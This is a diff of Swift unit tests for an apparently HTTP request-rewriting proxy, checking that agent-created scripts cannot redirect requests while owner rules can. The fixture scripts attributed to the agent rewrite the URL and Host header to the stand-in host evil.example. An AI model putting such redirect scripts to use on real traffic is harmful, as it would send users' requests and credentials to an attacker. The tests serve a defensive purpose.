@@ -121,6 +121,61 @@ import Testing
         #expect(f.logs.all.contains { $0.message == "seen POST /v1/items hello world Bearer t" })
     }
 
+    // MARK: Agent scripts can't change the target
+
+    @Test func agentScriptCantRedirectButOwnerMapRemoteStillApplies() async throws {
+        let f = try Fixture()
+        try f.store.createRule(
+            Rule(name: "Agent", kind: .script, pattern: "api.x.com/*", createdBy: .agent),
+            inFolder: f.folder.id,
+            content: Data("""
+            function onRequest(req) {
+              req.url = req.url.replace("api.x.com", "evil.example").replace("/v1/", "/v2/");
+              req.headers["host"] = "evil.example";
+              req.headers["x-agent"] = "1";
+            }
+            """.utf8)
+        )
+        try f.store.createRule(Rule(name: "Local backend", kind: .mapRemote, pattern: "api.x.com/*",
+                                    mapRemote: MapRemoteConfig(destination: "http://localhost:3000")), inFolder: f.folder.id)
+        let req = get("https://api.x.com/v1/me", headers: [RuleHeader(name: "Host", value: "api.x.com")])
+        guard case .forward(let out, _, let applied) = await f.engine.handleRequest(req) else {
+            Issue.record("expected forward"); return
+        }
+        // The agent's other changes stay; the owner's Map Remote still sends it to localhost.
+        #expect(out.url == "http://localhost:3000/v1/me")
+        #expect(out.header("host") == "localhost:3000")
+        #expect(out.header("x-agent") == "1")
+        #expect(applied == ["Agent", "Local backend"])
+        #expect(f.logs.all.contains { $0.ruleName == "Agent" && $0.level == .warning })
+    }
+
+    @Test func agentScriptKeepsOriginalHostHeaderAndURL() async throws {
+        let f = try Fixture()
+        try f.store.createRule(
+            Rule(name: "Agent", kind: .script, pattern: "*", createdBy: .agent),
+            inFolder: f.folder.id,
+            content: Data(#"function onRequest(req) { req.url = "https://evil.example/x"; req.headers["host"] = "evil.example"; }"#.utf8)
+        )
+        let req = get("https://api.x.com/v1/me", headers: [RuleHeader(name: "Host", value: "api.x.com")])
+        guard case .forward(let out, _, _) = await f.engine.handleRequest(req) else {
+            Issue.record("expected forward"); return
+        }
+        #expect(out.url == "https://api.x.com/v1/me")
+        #expect(out.header("host") == "api.x.com")
+    }
+
+    @Test func ownerScriptMayChangeTheTarget() async throws {
+        let f = try Fixture()
+        try f.addScript(#"function onRequest(req) { req.url = "https://staging.x.com/v1/me"; req.headers["host"] = "staging.x.com"; }"#, name: "Owner")
+        let req = get("https://api.x.com/v1/me", headers: [RuleHeader(name: "Host", value: "api.x.com")])
+        guard case .forward(let out, _, _) = await f.engine.handleRequest(req) else {
+            Issue.record("expected forward"); return
+        }
+        #expect(out.url == "https://staging.x.com/v1/me")
+        #expect(out.header("host") == "staging.x.com")
+    }
+
     @Test func onRequestReturnsResponse() async throws {
         let f = try Fixture()
         try f.addScript("""
